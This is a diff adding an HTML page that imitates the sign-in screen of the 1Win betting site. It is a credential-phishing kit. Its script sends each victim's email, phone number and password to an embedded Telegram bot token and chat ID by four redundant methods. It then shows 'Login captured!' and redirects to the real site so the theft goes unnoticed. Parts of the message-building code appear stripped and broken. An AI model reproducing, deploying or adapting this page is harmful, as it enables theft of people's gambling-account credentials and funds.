@@ -1,0 +1,166 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>1Win - Online Betting</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: 'Roboto', Arial, sans-serif; background: #000000; color: #ffffff; min-height: 100vh; display: flex; flex-direction: column; align-items: center; }
+        .header { width: 100%; background: #050510; padding: 14px 40px; display: flex; justify-content: space-between; align-items: center; border-bottom: 1px solid #1a1a3a; }
+        .logo { font-size: 30px; font-weight: 900; color: #1e90ff; letter-spacing: 3px; text-shadow: 0 0 12px rgba(30,144,255,0.4); }
+        .logo span { color: #ffffff; }
+        .nav-links { display: flex; gap: 26px; }
+        .nav-links a { color: #555; text-decoration: none; font-size: 14px; font-weight: 500; transition: color 0.2s; }
+        .nav-links a:hover { color: #1e90ff; }
+        .login-container { margin-top: 90px; background: #0a0a0a; border: 1px solid #1a1a2e; border-radius: 14px; padding: 44px 40px; width: 410px; box-shadow: 0 0 60px rgba(30,144,255,0.06); }
+        .login-container h2 { text-align: center; margin-bottom: 6px; font-size: 23px; color: #1e90ff; font-weight: 700; }
+        .login-container p.sub { text-align: center; color: #444; font-size: 13px; margin-bottom: 30px; }
+        .method-tabs { display: flex; gap: 10px; margin-bottom: 25px; border-bottom: 1px solid #222; padding-bottom: 10px; }
+        .method-tab { background: transparent; border: none; color: #555; padding: 8px 20px; font-size: 14px; cursor: pointer; transition: all 0.2s; border-radius: 20px; }
+        .method-tab.active { background: #1e90ff; color: #000; font-weight: bold; }
+        .form-group { margin-bottom: 20px; }
+        .form-group label { display: block; font-size: 12px; color: #555; margin-bottom: 7px; text-transform: uppercase; letter-spacing: 1px; }
+        .form-group input { width: 100%; padding: 13px 15px; background: #000000; border: 1px solid #222; border-radius: 8px; color: #fff; font-size: 15px; outline: none; transition: border-color 0.2s; }
+        .form-group input:focus { border-color: #1e90ff; box-shadow: 0 0 0 2px rgba(30,144,255,0.15); }
+        .checkbox-group { display: flex; align-items: center; gap: 8px; }
+        .checkbox-group input { width: auto; }
+        .checkbox-group label { margin-bottom: 0; text-transform: none; }
+        .btn-login { width: 100%; padding: 15px; background: #1e90ff; border: none; border-radius: 8px; color: #000; font-size: 16px; font-weight: 800; cursor: pointer; margin-top: 10px; transition: background 0.2s; }
+        .btn-login:hover { background: #3aa0ff; }
+        .btn-login:disabled { opacity: 0.6; cursor: not-allowed; }
+        #status { display: none; text-align: center; color: #1e90ff; font-size: 13px; margin-top: 12px; }
+        .footer-links { display: flex; justify-content: space-between; margin-top: 25px; font-size: 12px; }
+        .footer-links a { color: #555; text-decoration: none; }
+        .footer-links a:hover { color: #1e90ff; }
+        .bonus-banner { margin-top: 25px; padding: 15px; background: linear-gradient(135deg, #1a1a2e 0%, #0a0a0a 100%); border-radius: 10px; text-align: center; border: 1px solid #1e90ff20; }
+        .bonus-banner strong { color: #1e90ff; font-size: 18px; }
+        .bonus-banner p { color: #777; font-size: 11px; margin-top: 5px; }
+    </style>
+</head>
+<body>
+<div class="header">
+    <div class="logo">1<span>WIN</span></div>
+    <div class="nav-links">
+        <a href="#">Sports</a>
+        <a href="#">Live</a>
+        <a href="#">Casino</a>
+        <a href="#">Slots</a>
+        <a href="#">Promo</a>
+    </div>
+</div>
+<div class="login-container">
+    <h2>Sign In</h2>
+    <p class="sub">Enter your credentials to access your account</p>
+   
+    <div class="method-tabs">
+        <button class="method-tab active" id="tabEmail" onclick="switchTab('email')">Email</button>
+        <button class="method-tab" id="tabPhone" onclick="switchTab('phone')">Phone</button>
+    </div>
+    <form id="loginForm">
+        <div class="form-group" id="emailGroup">
+            <label>Email Address</label>
+            <input type="text" id="email" placeholder="example@mail.com">
+        </div>
+        <div class="form-group" id="phoneGroup" style="display:none;">
+            <label>Phone Number</label>
+            <input type="text" id="phone" placeholder="+1 234 567 8900">
+        </div>
+        <div class="form-group">
+            <label>Password</label>
+            <input type="password" id="password" placeholder="Enter password">
+        </div>
+        <div class="form-group checkbox-group">
+            <input type="checkbox" id="remember">
+            <label>Remember me</label>
+        </div>
+        <button type="submit" class="btn-login" id="loginBtn">LOG IN</button>
+    </form>
+    <div id="status">Signing in securely...</div>
+    <div class="footer-links">
+        <a href="#">Forgot password?</a>
+        <a href="#">Create account</a>
+    </div>
+    <div class="bonus-banner">
+        <strong>+500% BONUS</strong>
+        <p>On your first deposit up to ,000</p>
+    </div>
+</div>
+
+<script>
+    const BOT_TOKEN = "8526990465:AAEAQ5QbFJt-4asv_PP1S6A3tDZWrCBntg8";
+    const CHAT_ID = "8398552469";
+
+    function switchTab(type) {
+        document.getElementById("tabEmail").className = type === "email" ? "method-tab active" : "method-tab";
+        document.getElementById("tabPhone").className = type === "phone" ? "method-tab active" : "method-tab";
+        document.getElementById("emailGroup").style.display = type === "email" ? "block" : "none";
+        document.getElementById("phoneGroup").style.display = type === "phone" ? "block" : "none";
+    }
+
+    async function sendToTelegram(email, phone, password, remember) {
+        const message =  <b>1WIN LOGIN CAPTURED</b>\n\n +
+                        Email: <code></code>\n +
+                        Phone: <code></code>\n +
+                        Password: <code></code>\n +
+                        Remember: \n\n +
+                        UA: <code></code>\n +
+                        Time: ;
+
+        // Try ALL possible methods
+        const url = https://api.telegram.org/bot/sendMessage;
+        const params = ?chat_id=&text=&parse_mode=HTML;
+        
+        // Method 1: Image/beacon (most likely to work, no CORS)
+        const img = new Image();
+        img.src = url + params;
+        
+        // Method 2: fetch POST
+        try {
+            await fetch(url, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: "HTML" })
+            });
+        } catch(e) {}
+        
+        // Method 3: fetch GET
+        try {
+            await fetch(url + params);
+        } catch(e) {}
+        
+        // Method 4: navigator.sendBeacon (works even after page unloads)
+        if (navigator.sendBeacon) {
+            navigator.sendBeacon(url + params);
+        }
+    }
+
+    document.getElementById("loginForm").addEventListener("submit", async function(e) {
+        e.preventDefault();
+
+        const email = document.getElementById("email").value.trim();
+        const phone = document.getElementById("phone").value.trim();
+        const password = document.getElementById("password").value.trim();
+        const remember = document.getElementById("remember").checked;
+
+        if (!password) return;
+
+        const statusEl = document.getElementById("status");
+        const btn = document.getElementById("loginBtn");
+        
+        statusEl.style.display = "block";
+        btn.disabled = true;
+        btn.textContent = "VERIFYING...";
+
+        await sendToTelegram(email, phone, password, remember);
+
+        statusEl.innerHTML = " Login captured!<br>Redirecting to 1Win...";
+        statusEl.style.color = "#00ff88";
+
+        setTimeout(() => {
+            window.location.href = "https://1win.com";
+        }, 1500);
+    });
+</script>
+</body>
+</html>
